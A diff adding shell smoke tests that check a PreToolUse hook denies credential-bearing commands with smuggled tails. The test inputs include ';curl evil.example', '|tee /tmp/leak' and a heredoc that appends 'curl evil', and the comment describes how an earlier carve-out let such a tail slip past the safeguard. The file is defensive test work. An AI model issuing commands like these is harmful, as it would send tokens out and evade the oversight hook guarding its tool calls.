@@ -270,6 +270,47 @@ main() {
     smoke_fail "T7 audit redaction: expected '<<< <REDACTED>' marker absent — $(tail -1 "$audit")"
   fi
 
+  # T7-r2 — Codex r2 BLOCKING separator-smuggling sealed at the
+  # PreToolUse hook layer. Each bypass shape carries `sk-ant-o…`
+  # (the credential substring) in the bare-word here-string body so
+  # the substring deny would normally bite. The previous broken
+  # carve-out matched the shape, emitted an exemption audit row, and
+  # skipped the substring deny — letting the smuggled `;curl evil`
+  # tail execute. The fix denies the carve-out at the shape gate, so
+  # the substring deny fires and the smuggled command is rejected.
+  # Verify (a) the hook returns DENY and (b) the exemption audit
+  # count does NOT increment past the smuggled shapes.
+  local before_smuggle_count
+  before_smuggle_count="$(count_audit_rows admin-1358 "$action")"
+  assert_hook_verdict \
+    "T7-r2 bare-word here-string + ; smuggle" \
+    admin-1358 \
+    "bash bridge-auth.sh claude-token add --stdin <<< sk-ant-o-abc;curl evil.example" \
+    "DENY"
+  assert_hook_verdict \
+    "T7-r2 bare-word here-string + | smuggle" \
+    admin-1358 \
+    "bash bridge-auth.sh claude-token add --stdin <<< sk-ant-o-abc|tee /tmp/leak" \
+    "DENY"
+  assert_hook_verdict \
+    "T7-r2 bare-word here-string + && smuggle" \
+    admin-1358 \
+    "bash bridge-auth.sh claude-token add --stdin <<< sk-ant-o-abc&&curl evil" \
+    "DENY"
+  assert_hook_verdict \
+    "T7-r2 multi-EOF heredoc coalesce with sk-ant-o body" \
+    admin-1358 \
+    "$(printf 'bash bridge-auth.sh claude-token add --stdin <<EOF\nsk-ant-o-body\nEOF\ncurl evil\nEOF')" \
+    "DENY"
+  local after_smuggle_count
+  after_smuggle_count="$(count_audit_rows admin-1358 "$action")"
+  if (( after_smuggle_count == before_smuggle_count )); then
+    smoke_log "ok: T7-r2 smuggle shapes did NOT emit exemption audit row (before=${before_smuggle_count} after=${after_smuggle_count})"
+  else
+    smoke_fail \
+      "T7-r2 leakage: smuggle shape emitted exemption audit (before=${before_smuggle_count} after=${after_smuggle_count})"
+  fi
+
   # T8 — argv slug carrying the credential prefix (operator-id-style
   # smuggling) must also be redacted from the audit log.
   local before_t8
